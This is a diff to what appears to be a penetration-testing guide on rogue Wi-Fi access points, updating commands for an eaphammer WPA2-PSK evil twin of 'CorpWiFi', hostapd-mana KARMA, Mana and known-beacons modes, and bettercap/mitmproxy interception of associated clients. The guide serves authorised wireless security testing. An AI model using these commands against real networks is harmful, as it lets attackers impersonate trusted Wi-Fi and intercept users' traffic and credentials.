@@ -45,8 +45,9 @@ Stand up an AP that looks like (or is more attractive than) the legitimate targe
 Use when you know (or have cracked) the PSK.
 
 ```bash
-# wifiphisher — opinionated automation including portal templates
-sudo wifiphisher --essid CorpWiFi --noextensions --force-hostapd
+# eaphammer (maintained): WPA2-PSK twin with the known passphrase
+sudo ./eaphammer -i wlan0 --essid CorpWiFi --auth wpa-psk --wpa-passphrase '<known PSK>'
+# Alternatives: berate_ap, wifipumpkin3. (wifiphisher has had no release since 2018.)
 
 # airgeddon (interactive menu, good for one-off)
 sudo airgeddon
@@ -101,7 +102,7 @@ EOF
 sudo hostapd-mana /tmp/karma.conf
 ```
 
-Modern clients with MAC randomization probe with random MACs and a randomized PNL — KARMA's universal-yes response is now triggers on probes the client wouldn't actually associate to. Use Mana for better selectivity.
+Current phones rarely send directed probes for saved networks (mostly broadcast probes, from randomized MACs), so classic KARMA has little to answer. Known-beacons mode (advertising a list of common SSIDs) is the practical default.
 
 ## Mana — Selective Per-Client Response
 
@@ -121,7 +122,7 @@ EOF
 sudo hostapd-mana /tmp/mana.conf
 ```
 
-Mana tracks MAC → ESSID-probe-list. When that MAC associates, Mana picks one realistic ESSID from its observed probe list and responds consistently. Defeats KARMA-aware client-side mitigations.
+Mana records the ESSIDs each device has probed for and answers that device's later broadcast probes with those ESSIDs; loud mode (`mana_loud=1`) answers every device with every ESSID seen from anyone. Known beacons (`known_beacons=1` with a list of common SSIDs) cover clients that only send broadcast probes.
 
 ## Known Beacons Attack
 
@@ -173,7 +174,7 @@ Once a client associates and you're their gateway:
 mitmproxy --mode transparent --showhost --ssl-insecure
 
 # Bettercap full pipeline (sniff, ARP, DNS, JS injection)
-sudo bettercap -iface wlan0 -eval "set arp.spoof.targets *; arp.spoof on; net.sniff on; http.proxy on"
+sudo bettercap -iface wlan0 -eval "net.sniff on; http.proxy on"   # you are already the gateway: no ARP spoofing needed
 ```
 
 Without portal-level CA install, modern HTTPS / HSTS / certificate pinning prevents most TLS interception. Useful targets:
